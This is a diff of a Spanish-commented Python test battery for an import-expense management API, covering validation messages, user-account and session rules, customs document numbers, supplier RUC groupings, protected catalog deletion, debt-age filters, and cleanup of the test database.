+r_k7a = c.post("/gastos/", json={"id_dam": dk6, "id_concepto": c_otro.id_concepto, "id_proveedor": prov_ext["id_proveedor"],
+                                "id_tipo_doc": doc.id_tipo_doc, "monto_original": "10.123"}, headers=H["logi"])
+r_k7b = c.post("/vouchers/", json={"banco_id": banco.id_banco, "id_importador": imp.id_importador, "numero_operacion": "   ",
+                                   "monto_total": "abc", "moneda": "USD", "fecha_transferencia": "ayer"}, headers=H["teso"])
+chk("K7", "Mensajes 422 en español con el nombre del campo",
+    "Monto admite como máximo 2 decimales." in mensajes(r_k7a)
+    and "N° de operación: no puede quedar vacío." in mensajes(r_k7b) and "Monto del voucher debe ser un número" in mensajes(r_k7b)
+    and "Fecha de transferencia no es una fecha válida" in mensajes(r_k7b),
+    f"{mensajes(r_k7a)[:60]} / {mensajes(r_k7b)[:110]}")
+
+# K8: expediente con fechas al revés o factura repetida
+r_k8a = c.post("/maestros/", json={"numero_factura": "F-K8", "fecha_embarque": "2026-03-10", "fecha_arribo": "2026-03-01"}, headers=H["logi"])
+r_k8b = c.post("/maestros/", json={"numero_factura": " F-K4 "}, headers=H["logi"])
+r_k8c = c.put(f"/maestros/{mk4}", json={"fecha_embarque": "2026-03-10", "fecha_arribo": "2026-03-01"}, headers=H["logi"])
+chk("K8", "Expediente: arribo antes que embarque -> 422 (al crear y al editar); factura repetida -> 400 con mensaje (antes 500)",
+    r_k8a.status_code == 422 and "arribo" in mensajes(r_k8a) and r_k8b.status_code == 400 and "F-K4" in det(r_k8b)
+    and r_k8c.status_code == 422,
+    f"{r_k8a.status_code} / {r_k8b.status_code} {det(r_k8b)[:50]} / {r_k8c.status_code}")
+
+# ==========================================
 # 4. PRUEBA DE CONCURRENCIA REAL (PostgreSQL)
 # ==========================================
 print("\n=========== D) PRUEBA DE CONCURRENCIA REAL (PostgreSQL) ===========")
@@ -597,15 +866,242 @@ concurrencia_ok = cond_a and cond_b and cond_c and cond_d
 evid_conc = f"200: {count_200}, 400: {count_400}, 409: {count_409}, 500: {count_500}, otros: {otros_codes} | Saldo final: {saldo_final} | Suma debitada: {suma_pagos}"
 chk("CONC-01", "Concurrencia real: 20 pagos simultáneos contra voucher de USD 1000", concurrencia_ok, evid_conc)
 
+# ==========================================
+# L) CUENTAS DE USUARIO (pantalla de usuarios)
+# ==========================================
+print("\n=========== L) CUENTAS DE USUARIO ===========")
+import jwt as _jwt
+from security import ALGORITHM as _ALG, SECRET_KEY as _SK
+limiter.enabled = False
+
+
+def tok_emitido_hace(nombre, segundos=30):
+    """Token como el de una sesión abierta hace `segundos` (para probar el cierre de sesiones)."""
+    u = db.query(models.Usuario).filter_by(username=nombre).first()
+    ahora = datetime.datetime.now(datetime.timezone.utc)
+    carga = {"sub": nombre, "id_rol": u.id_rol, "id_usuario": u.id_usuario,
+             "iat": ahora - datetime.timedelta(seconds=segundos), "exp": ahora + datetime.timedelta(minutes=30)}
+    return {"Authorization": "Bearer " + _jwt.encode(carga, _SK, algorithm=_ALG)}
+
+
+r_l1a = c.get("/usuarios/", headers=H["admin"])
+r_l1b = c.get("/usuarios/", headers=H["teso"])
+r_l1c = c.post("/usuarios/", json={"username": "otro.correo", "email": "ADMIN@x.test", "password": "Clave-Segura-1", "id_rol": 2}, headers=H["admin"])
+chk("L1", "Solo el Administrador lista usuarios (sin contraseña); un correo ya usado se rechaza (sin importar mayúsculas)",
+    r_l1a.status_code == 200 and all("password" not in str(u.keys()) for u in r_l1a.json()) and r_l1b.status_code == 403
+    and r_l1c.status_code == 400 and "correo" in det(r_l1c),
+    f"{r_l1a.status_code} / {r_l1b.status_code} / {r_l1c.status_code} {det(r_l1c)[:50]}")
+
+id_admin = users["admin"]
+r_l2a = c.put(f"/usuarios/{id_admin}", json={"is_active": False}, headers=H["admin"])
+r_l2b = c.put(f"/usuarios/{id_admin}", json={"id_rol": 2}, headers=H["admin"])
+chk("L2", "El Administrador no puede desactivarse ni quitarse su rol (no se queda el sistema sin administrador)",
+    r_l2a.status_code == 400 and "propia cuenta" in det(r_l2a) and r_l2b.status_code == 400,
+    f"{r_l2a.status_code} {det(r_l2a)[:40]} / {r_l2b.status_code} {det(r_l2b)[:50]}")
+
+# Un segundo administrador que intenta desactivar al único otro: queda uno activo, sí se puede; el último, no
+r_l3 = c.post("/usuarios/", json={"username": "admin2", "email": "admin2@x.test", "password": "Clave-Segura-1", "id_rol": 1}, headers=H["admin"])
+H["admin2"] = tok_emitido_hace("admin2")
+r_l3a = c.put(f"/usuarios/{id_admin}", json={"is_active": False}, headers=H["admin2"])      # quedan 2 -> se puede
+r_l3b = c.put(f"/usuarios/{r_l3.json()['id_usuario']}", json={"id_rol": 2}, headers=H["admin2"])  # a sí mismo -> no
+r_l3c = c.get("/usuarios/", headers=H["admin"])                                              # admin desactivado: 401 ya
+r_l3d = c.put(f"/usuarios/{id_admin}", json={"is_active": True}, headers=H["admin2"])
+chk("L3", "Desactivar a un usuario corta su sesión de inmediato; reactivarlo la devuelve",
+    r_l3.status_code == 200 and r_l3a.status_code == 200 and r_l3b.status_code == 400 and r_l3c.status_code == 401
+    and r_l3d.status_code == 200 and c.get("/usuarios/", headers=H["admin"]).status_code == 200,
+    f"{r_l3.status_code} / {r_l3a.status_code} / {r_l3b.status_code} / {r_l3c.status_code} / {r_l3d.status_code}")
+
+# El cambio de rol rige en la siguiente petición (el rol se lee de la base, no del token)
+r_l4 = c.post("/usuarios/", json={"username": "rol.cambia", "email": "rol.cambia@x.test", "password": "Clave-Segura-1", "id_rol": 4}, headers=H["admin"])
+H["rolc"] = tok_emitido_hace("rol.cambia")
+r_l4a = c.post("/maestros/", json={"numero_factura": "F-L4-A"}, headers=H["rolc"])
+c.put(f"/usuarios/{r_l4.json()['id_usuario']}", json={"id_rol": 2}, headers=H["admin"])
+r_l4b = c.post("/maestros/", json={"numero_factura": "F-L4-B"}, headers=H["rolc"])
+chk("L4", "Cambiar el rol rige de inmediato: como Auditoría no crea expedientes (403); como Logística sí (200)",
+    r_l4a.status_code == 403 and r_l4b.status_code == 200, f"{r_l4a.status_code} / {r_l4b.status_code}")
+
+# Restablecer la contraseña cierra las sesiones abiertas con la anterior
+id_rolc = r_l4.json()["id_usuario"]
+sesion_vieja = tok_emitido_hace("rol.cambia")
+r_l5a = c.put(f"/usuarios/{id_rolc}/clave", json={"password": "corta"}, headers=H["admin"])
+r_l5b = c.put(f"/usuarios/{id_rolc}/clave", json={"password": "Nueva-Clave-22"}, headers=H["admin"])
+r_l5c = c.get("/maestros/", headers=sesion_vieja)
+r_l5d = c.post("/login", data={"username": "rol.cambia", "password": "Nueva-Clave-22"}, headers={"X-Auth-Mode": "bearer"})
+chk("L5", "Restablecer contraseña: exige contraseña segura, cierra la sesión anterior (401) y la nueva permite entrar",
+    r_l5a.status_code == 422 and r_l5b.status_code == 200 and r_l5c.status_code == 401 and "contraseña cambió" in det(r_l5c)
+    and r_l5d.status_code == 200,
+    f"{r_l5a.status_code} / {r_l5b.status_code} / {r_l5c.status_code} {det(r_l5c)[:40]} / login {r_l5d.status_code}")
+
+# Cambio de la contraseña propia
+propia = {"Authorization": f"Bearer {r_l5d.json().get('access_token')}"}
+time.sleep(1.1)   # la nueva marca de cambio debe quedar después de la emisión de esta sesión
+r_l6a = c.put("/usuarios/me/clave", json={"clave_actual": "equivocada", "clave_nueva": "Otra-Clave-333"}, headers=propia)
+r_l6b = c.put("/usuarios/me/clave", json={"clave_actual": "Nueva-Clave-22", "clave_nueva": "Nueva-Clave-22"}, headers=propia)
+r_l6c = c.put("/usuarios/me/clave", json={"clave_actual": "Nueva-Clave-22", "clave_nueva": "Otra-Clave-333"}, headers=propia)
+r_l6d = c.get("/maestros/", headers=propia)
+chk("L6", "Contraseña propia: exige la actual y una distinta; al cambiarla la sesión se cierra para entrar con la nueva",
+    r_l6a.status_code == 400 and r_l6b.status_code == 400 and r_l6c.status_code == 200 and r_l6d.status_code == 401,
+    f"{r_l6a.status_code} / {r_l6b.status_code} / {r_l6c.status_code} / {r_l6d.status_code}")
+limiter.enabled = True
+
+# ==========================================
+# M) C.D.A. EN LOS GASTOS DEL ESTADO
+# ==========================================
+print("\n=========== M) C.D.A. EN LOS GASTOS DEL ESTADO ===========")
+m_m = mk_maestro("F-M1"); d_m = mk_dam(m_m, "DAM-M1")
+dam_m = db.get(models.DetalleDam, d_m).numero_de_dam              # 118-2026-10-0000NN
+aduana_m, anio_m, reg_m, num_m = dam_m.split("-")
+def gasto_estado(concepto, numero):
+    return c.post("/gastos/", json={"id_dam": d_m, "id_concepto": concepto, "id_proveedor": prov.id_proveedor,
+                                     "id_tipo_doc": doc.id_tipo_doc, "monto_original": "50", "numero_documento": numero}, headers=H["logi"])
+cda_m = f"{aduana_m}-{anio_m}-{reg_m}-{num_m}-25-4-01"             # escrito con año de 4 dígitos
+r_m1a = gasto_estado(c_perc.id_concepto, cda_m)
+r_m1b = gasto_estado(c_trib.id_concepto, "F001-5")
+r_m1c = gasto_estado(c_otro.id_concepto, "L/C 118-2026-382310")    # flete con proveedor del Estado: texto libre
+chk("M1", "Gasto del Estado: el C.D.A. se guarda como lo imprime SUNAT (año de 2 dígitos); un tributo con comprobante -> 422; un concepto sin clase aduanera no exige C.D.A.",
+    r_m1a.json().get("numero_documento") == f"{aduana_m}-{anio_m[2:]}-{reg_m}-{num_m}-25-4-01" and r_m1b.status_code == 422
+    and "C.D.A." in str(r_m1b.json().get("detail")) and r_m1c.status_code == 200,
+    f"{r_m1a.json().get('numero_documento')} / {r_m1b.status_code} / {r_m1c.status_code}")
+
+r_m2 = gasto_estado(c_perc.id_concepto, f"{aduana_m} {anio_m[2:]} {reg_m} {num_m} 25 4 01")
+chk("M2", "El mismo C.D.A. escrito de otra forma es el mismo documento: el candado anti-duplicados lo rechaza",
+    r_m2.status_code == 400 and "Duplicidad" in det(r_m2), f"{r_m2.status_code} {det(r_m2)[:60]}")
+
+# ==========================================
+# N) MENSAJE CLARO CUANDO UN RUC O NOMBRE YA EXISTE
+# ==========================================
+print("\n=========== N) RUC O NOMBRE YA REGISTRADO ===========")
+r_n0 = c.post("/proveedores/", json={"nombre": "PROVEEDOR N1", "ruc": "20616053702"}, headers=H["logi"])
+c.delete(f"/proveedores/{r_n0.json().get('id_proveedor')}", headers=H["logi"])          # baja lógica
+r_n1 = c.post("/proveedores/", json={"nombre": "OTRO NOMBRE N1", "ruc": "20616053702"}, headers=H["logi"])
+chk("N1", "Un RUC ya registrado (aunque esté desactivado) se informa con el nombre del registro y cómo restaurarlo",
+    r_n0.status_code == 200 and r_n1.status_code == 400 and "PROVEEDOR N1" in det(r_n1) and "DESACTIVADO" in str(r_n1.json().get("detail")),
+    f"{r_n0.status_code} / {r_n1.status_code} {det(r_n1)}")
+
+# ==========================================
+# O) AGENCIAS DE ADUANA COMO GRUPOS DE RUC
+# ==========================================
+print("\n=========== O) AGENCIAS COMO GRUPOS DE RUC ===========")
+r_o0 = c.post("/agentes/", json={"nombre": "AGENCIA O GRUPO"}, headers=H["logi"])
+r_o0b = c.post("/agentes/", json={"nombre": "AGENCIA O OTRA"}, headers=H["logi"])
+id_ag_o, id_ag_o2 = r_o0.json().get("id_agente"), r_o0b.json().get("id_agente")
+p_o1 = c.post("/proveedores/", json={"nombre": "AGENCIA O SAC", "ruc": ruc_valido("2061000001")}, headers=H["logi"]).json()
+p_o2 = c.post("/proveedores/", json={"nombre": "AGENCIA O LOGISTICA SAC", "ruc": ruc_valido("2061000002")}, headers=H["logi"]).json()
+p_o3 = c.post("/proveedores/", json={"nombre": "PROVEEDOR O SIN RUC"}, headers=H["logi"]).json()
+r_o1a = c.put(f"/agentes/{id_ag_o}/rucs/{p_o1['id_proveedor']}", headers=H["logi"])
+r_o1b = c.put(f"/agentes/{id_ag_o}/rucs/{p_o2['id_proveedor']}", headers=H["logi"])
+r_o1c = c.get(f"/agentes/{id_ag_o}/rucs", headers=H["audi"])
+r_o1d = c.put(f"/agentes/{id_ag_o2}/rucs/{p_o1['id_proveedor']}", headers=H["logi"])      # ya es de otra agencia
+r_o1e = c.put(f"/agentes/{id_ag_o}/rucs/{p_o3['id_proveedor']}", headers=H["logi"])       # sin RUC
+r_o1f = c.put(f"/agentes/{id_ag_o}/rucs/{p_o2['id_proveedor']}", headers=H["audi"])       # Auditoría no escribe
+chk("O1", "Una agencia agrupa varios RUC (proveedores); un RUC no puede estar en dos agencias ni se agrega un proveedor sin RUC; Auditoría solo lee",
+    r_o0.status_code == 200 and r_o1a.status_code == 200 and r_o1b.status_code == 200
+    and sorted(x["nombre"] for x in r_o1c.json()) == ["AGENCIA O LOGISTICA SAC", "AGENCIA O SAC"]
+    and r_o1d.status_code == 400 and "AGENCIA O GRUPO" in det(r_o1d) and r_o1e.status_code == 400 and r_o1f.status_code == 403,
+    f"{r_o1a.status_code}/{r_o1b.status_code} {len(r_o1c.json())} / {r_o1d.status_code} {det(r_o1d)[:50]} / {r_o1e.status_code} / {r_o1f.status_code}")
+
+r_o2a = c.delete(f"/agentes/{id_ag_o}/rucs/{p_o2['id_proveedor']}", headers=H["logi"])
+r_o2b = c.delete(f"/agentes/{id_ag_o2}/rucs/{p_o1['id_proveedor']}", headers=H["logi"])   # no es de esa agencia
+prov_o2 = next((x for x in c.get("/proveedores/", headers=H["logi"]).json() if x["id_proveedor"] == p_o2["id_proveedor"]), None)
+m_o = c.post("/maestros/", json={"numero_factura": "F-O2", "id_agente": id_ag_o}, headers=H["logi"]).json()
+lookup_o = next((x for x in c.get("/maestros/lookup", headers=H["logi"]).json() if x["id_maestro"] == m_o.get("id_maestro")), {})
+chk("O2", "Quitar un RUC del grupo no borra el proveedor; el expediente informa su agencia (para ordenar los RUC al registrar gastos)",
+    r_o2a.status_code == 200 and prov_o2 is not None and prov_o2["id_agente"] is None and r_o2b.status_code == 400
+    and lookup_o.get("id_agente") == id_ag_o,
+    f"{r_o2a.status_code} / proveedor={prov_o2 and prov_o2['id_agente']} / {r_o2b.status_code} / lookup={lookup_o.get('id_agente')}")
+
+# ==========================================
+# P) BORRAR UN CATÁLOGO EN USO NUNCA DEJA HUÉRFANOS (caso real: proveedor SUNAT borrado con gastos)
+# ==========================================
+print("\n=========== P) BORRADO DE CATÁLOGOS EN USO ===========")
+prov_p = c.post("/proveedores/", json={"nombre": "PROVEEDOR P1", "ruc": ruc_valido("2062000001")}, headers=H["logi"]).json()
+conc_p = c.post("/conceptos/", json={"nombre": "CONCEPTO P1"}, headers=H["admin"]).json()
+doc_p = c.post("/tipos-documento/", json={"nombre_documento": "DOC P1", "multiplicador_financiero": 1}, headers=H["admin"]).json()
+m_p = mk_maestro("F-P1"); d_p = mk_dam(m_p, "DAM-P1")
+g_p = c.post("/gastos/", json={"id_dam": d_p, "id_concepto": conc_p["id_concepto"], "id_proveedor": prov_p["id_proveedor"],
+                               "id_tipo_doc": doc_p["id_tipo_doc"], "monto_original": "40"}, headers=H["logi"]).json()["id_gasto"]
+c.delete(f"/proveedores/{prov_p['id_proveedor']}", headers=H["logi"])                  # baja lógica, como en el caso real
+r_p1a = c.delete(f"/proveedores/{prov_p['id_proveedor']}/fisico", headers=H["admin"])
+r_p1b = c.delete(f"/conceptos/{conc_p['id_concepto']}/fisico", headers=H["admin"])
+r_p1c = c.delete(f"/tipos-documento/{doc_p['id_tipo_doc']}/fisico", headers=H["admin"])
+g_p_bd = gasto(g_p)
+chk("P1", "Borrar definitivamente un proveedor, concepto o tipo de documento usado por un gasto se rechaza y el gasto conserva sus datos (antes quedaban en NULL)",
+    r_p1a.status_code == 400 and r_p1b.status_code == 400 and r_p1c.status_code == 400
+    and g_p_bd.id_proveedor == prov_p["id_proveedor"] and g_p_bd.id_concepto == conc_p["id_concepto"] and g_p_bd.id_tipo_doc == doc_p["id_tipo_doc"],
+    f"{r_p1a.status_code}/{r_p1b.status_code}/{r_p1c.status_code} proveedor={g_p_bd.id_proveedor} concepto={g_p_bd.id_concepto} doc={g_p_bd.id_tipo_doc}")
+
+# Gasto que ya quedó sin proveedor (como los de la DAM #8): las listas no se caen y se puede eliminar
+from sqlalchemy import text as _texto
+db.execute(_texto("UPDATE registro_gastos SET id_proveedor = NULL WHERE id_gasto = :g"), {"g": g_p}); db.commit()
+r_p2a = c.get("/gastos/", params={"search": num_dam("DAM-P1")}, headers=H["logi"])
+r_p2b = c.get(f"/maestros/{m_p}/liquidacion-gastos", headers=H["logi"])
+r_p2c = c.get("/gastos/exportar", params={"search": num_dam("DAM-P1")}, headers=H["audi"])
+r_p2d = c.request("DELETE", f"/gastos/{g_p}?forzar_reversion_pagos=true", json={"motivo": "Prueba P2: gasto sin proveedor"}, headers=H["logi"])
+r_p2e = c.request("DELETE", f"/dams/{d_p}", json={"motivo": "Prueba P2: DAM sin gastos"}, headers=H["logi"])
+chk("P2", "Un gasto que perdió su proveedor no tumba las listas (gastos, liquidación, Excel) y se puede eliminar, y luego su DAM",
+    r_p2a.status_code == 200 and len(r_p2a.json().get("data", [])) == 1 and r_p2b.status_code == 200 and r_p2c.status_code == 200
+    and r_p2d.status_code == 200 and r_p2e.status_code == 200,
+    f"lista={r_p2a.status_code} liquidación={r_p2b.status_code} excel={r_p2c.status_code} borrar gasto={r_p2d.status_code} {det(r_p2d)[:40]} borrar DAM={r_p2e.status_code} {det(r_p2e)[:40]}")
+
+# ==========================================
+# Q) DOCUMENTO DE COBRANZA (número libre) Y FECHA DE EMISIÓN
+# ==========================================
+print("\n=========== Q) DOCUMENTO DE COBRANZA Y FECHA DE EMISIÓN ===========")
+tipo_cob = c.post("/tipos-documento/", json={"nombre_documento": "DOC COBRANZA Q1", "multiplicador_financiero": 1, "exige_formato_comprobante": False}, headers=H["admin"]).json()
+prov_q = c.post("/proveedores/", json={"nombre": "NAVIERA Q1 SAC", "ruc": ruc_valido("2063000001")}, headers=H["logi"]).json()   # proveedor NACIONAL
+m_q = mk_maestro("F-Q1"); d_q = mk_dam(m_q, "DAM-Q1")
+def gasto_q(tipo, numero, **extra):
+    return c.post("/gastos/", json={"id_dam": d_q, "id_concepto": c_otro.id_concepto, "id_proveedor": prov_q["id_proveedor"],
+                                     "id_tipo_doc": tipo, "monto_original": "87", "moneda": "USD", "numero_documento": numero, **extra}, headers=H["logi"])
+r_q1a = gasto_q(tipo_cob["id_tipo_doc"], " LIMA261100260 ")
+r_q1b = gasto_q(doc.id_tipo_doc, "LIMA261100261")                       # FACTURA sigue exigiendo SERIE-NÚMERO
+r_q1c = gasto_q(doc.id_tipo_doc, "F001-9")
+r_q1d = c.put(f"/gastos/{r_q1c.json().get('id_gasto')}", json={"id_tipo_doc": tipo_cob["id_tipo_doc"], "numero_documento": "LIMA261100262"}, headers=H["logi"])
+chk("Q1", "Documento de cobranza (tipo de número libre): acepta LIMA261100260 aunque el proveedor sea nacional; la factura sigue exigiendo SERIE-NÚMERO; se puede cambiar de tipo al editar",
+    r_q1a.status_code == 200 and r_q1a.json().get("numero_documento") == "LIMA261100260" and r_q1b.status_code == 422
+    and r_q1c.status_code == 200 and r_q1d.status_code == 200 and r_q1d.json().get("numero_documento") == "LIMA261100262",
+    f"{r_q1a.status_code} {r_q1a.json().get('numero_documento')} / {r_q1b.status_code} / {r_q1c.status_code} / {r_q1d.status_code}")
+
+# Fecha de emisión y antigüedad de la deuda
+hoy_q = datetime.date.today()
+g_viejo = gasto_q(doc.id_tipo_doc, "F009-1", fecha_emision=str(hoy_q - datetime.timedelta(days=40))).json()
+g_medio = gasto_q(doc.id_tipo_doc, "F009-2", fecha_emision=str(hoy_q - datetime.timedelta(days=15))).json()
+g_nuevo = gasto_q(doc.id_tipo_doc, "F009-3", fecha_emision=str(hoy_q - datetime.timedelta(days=2))).json()
+g_pagado_q = gasto_q(doc.id_tipo_doc, "F009-4", fecha_emision=str(hoy_q - datetime.timedelta(days=60))).json()
+v_q = mk_voucher(200, num="OP-Q1"); pagar2(g_pagado_q["id_gasto"], v_q["id_voucher"], 87, "USD")
+def ids_antiguedad(tramo):
+    r = c.get("/gastos/", params={"antiguedad": tramo, "limit": 100}, headers=H["logi"])
+    return {g["id_gasto"] for g in r.json().get("data", [])}, r.status_code
+mas30, s1 = ids_antiguedad("MAS_DE_30_DIAS"); medio, s2 = ids_antiguedad("DE_8_A_30_DIAS"); hasta7, s3 = ids_antiguedad("HASTA_7_DIAS")
+r_q2e = c.get("/gastos/", params={"antiguedad": "VENCIDOS"}, headers=H["logi"])
+chk("Q2", "Fecha de emisión se guarda y filtra la antigüedad de la deuda pendiente (más de 30 / 8 a 30 / hasta 7 días); lo pagado no cuenta; valor inválido -> 422",
+    g_viejo["fecha_emision"] == str(hoy_q - datetime.timedelta(days=40)) and g_viejo["id_gasto"] in mas30 and g_viejo["id_gasto"] not in medio
+    and g_medio["id_gasto"] in medio and g_nuevo["id_gasto"] in hasta7 and g_pagado_q["id_gasto"] not in mas30
+    and (s1, s2, s3) == (200, 200, 200) and r_q2e.status_code == 422,
+    f"viejo en +30={g_viejo['id_gasto'] in mas30} medio={g_medio['id_gasto'] in medio} nuevo={g_nuevo['id_gasto'] in hasta7} pagado fuera={g_pagado_q['id_gasto'] not in mas30} / inválido={r_q2e.status_code}")
+
+r_q3 = c.get("/reportes/analytics-cockpit", headers=H["admin"])
+sem = (r_q3.json() or {}).get("semaforo_tesoreria", {}).get("usd", {}) if r_q3.status_code == 200 else {}
+chk("Q3", "El semáforo de Tesorería informa la deuda por antigüedad desde la emisión (tres tramos y total)",
+    r_q3.status_code == 200 and {"HASTA_7_DIAS", "DE_8_A_30_DIAS", "MAS_DE_30_DIAS", "total_deuda"} <= set(sem)
+    and float(sem.get("MAS_DE_30_DIAS", 0)) >= 87 and float(sem.get("total_deuda", 0)) >= float(sem.get("MAS_DE_30_DIAS", 0)),
+    f"{r_q3.status_code} {sem}")
+
 fallas = [x for x in R if not x[2]]
 print(f"\nRESUMEN TOTAL: {len(R)-len(fallas)}/{len(R)} pruebas pasan." + (" Fallan: " + ", ".join(x[0] for x in fallas) if fallas else ""))
 
 # ==========================================
 # 5. LIMPIEZA FINAL DE LA BASE DE PRUEBAS
 # ==========================================
-print("\n[LIMPIEZA FINAL] Limpiando la base de datos importaciones_test ...")
 db.close()
-with engine_clean.connect() as conn:
-    conn.execute(text("DROP SCHEMA public CASCADE; CREATE SCHEMA public;"))
-print("✅ [LIMPIEZA FINAL] Esquema public limpiado.")
+if os.environ.get("CONSERVAR_BASE_PRUEBAS") == "1":
+    # Útil para depurar: deja los datos generados por la batería en la base de pruebas
+    print(f"\n[LIMPIEZA FINAL] Omitida (CONSERVAR_BASE_PRUEBAS=1): los datos quedan en {db_name}.")
+else:
+    print(f"\n[LIMPIEZA FINAL] Limpiando la base de datos {db_name} ...")
+    with engine_clean.connect() as conn:
+        conn.execute(text("DROP SCHEMA public CASCADE; CREATE SCHEMA public;"))
+    print("✅ [LIMPIEZA FINAL] Esquema public limpiado.")
 
+# Código de salida distinto de cero si alguna verificación falló (lo usan pytest y la integración continua)
+sys.exit(1 if fallas else 0)
